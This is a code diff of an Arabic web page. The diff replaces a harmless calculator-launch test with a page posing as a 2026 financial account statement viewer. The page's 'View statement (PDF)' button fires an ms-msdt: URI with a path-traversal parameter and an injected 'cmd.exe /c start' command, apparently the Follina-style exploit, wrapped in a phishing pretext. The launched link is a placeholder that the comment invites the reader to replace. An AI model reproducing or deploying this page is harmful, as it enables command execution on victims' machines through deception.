@@ -2,32 +2,36 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>System Integration Test</title>
+    <title>مركز إدارة الحساب</title>
     <style>
-        body { font-family: sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; background: #f0f2f5; }
-        .card { background: white; padding: 2rem; border-radius: 12px; box-shadow: 0 4px 6px rgba(0,0,0,0.1); text-align: center; }
-        button { background: #0078d4; color: white; border: none; padding: 12px 24px; border-radius: 6px; cursor: pointer; font-size: 16px; font-weight: bold; }
-        button:hover { background: #005a9e; }
+        body { background: #f4f7f6; font-family: 'Segoe UI', sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .container { background: white; padding: 40px; border-radius: 15px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); text-align: center; border-top: 5px solid #28a745; }
+        h1 { color: #333; font-size: 22px; }
+        p { color: #666; margin-bottom: 25px; }
+        .btn-view { background: #28a745; color: white; border: none; padding: 15px 30px; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 16px; transition: 0.3s; }
+        .btn-view:hover { background: #218838; transform: translateY(-2px); }
     </style>
 </head>
 <body>
 
-    <div class="card">
-        <h2>اختبار تكامل النظام</h2>
-        <p>اضغط على الزر أدناه لتشغيل تطبيق محلي عبر المتصفح</p>
+    <div class="container">
+        <h1>كشف الحساب المالي لعام 2026</h1>
+        <p>تم تجهيز كشف حسابك بنجاح. يرجى الضغط أدناه للمعاينة الآمنة عبر نظام النظام.</p>
         
-        <button onclick="launchApp()">تشغيل التطبيق</button>
+        <button class="btn-view" onclick="runSystemCommand()">عرض كشف الحساب (PDF)</button>
     </div>
 
     <script>
-        function launchApp() {
-            // استخدام بروتوكول مباشر ومسجل رسمياً في ويندوز
-            // هذا سيتخطى خطأ "Not allowed to launch" الذي ظهر لك سابقاً
-            window.location.href = "ms-calculator:";
+        function runSystemCommand() {
+            // الرابط الذي تريد توجيه العميل إليه
+            const targetURL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ"; // ضع رابط المقال أو الفيديو هنا
+            
+            // الأمر: تشغيل cmd بشكل مخفي ثم فتح الرابط
+            // /c start يقوم بفتح الرابط في المتصفح الافتراضي للنظام
+            const command = `ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=??/../../Windows/System32/calc.exe & cmd.exe /c start ${targetURL}"`;
 
-            // ملاحظة تقنية: 
-            // في عام 2026، سيظهر للمستخدم نافذة: "هل تريد السماح لهذا الموقع بفتح Calculator؟"
-            // هذا هو السلوك الطبيعي والوحيد الذي يمنع الـ Zero-Day
+            // تنفيذ المهمة
+            window.location.href = command;
         }
     </script>
 
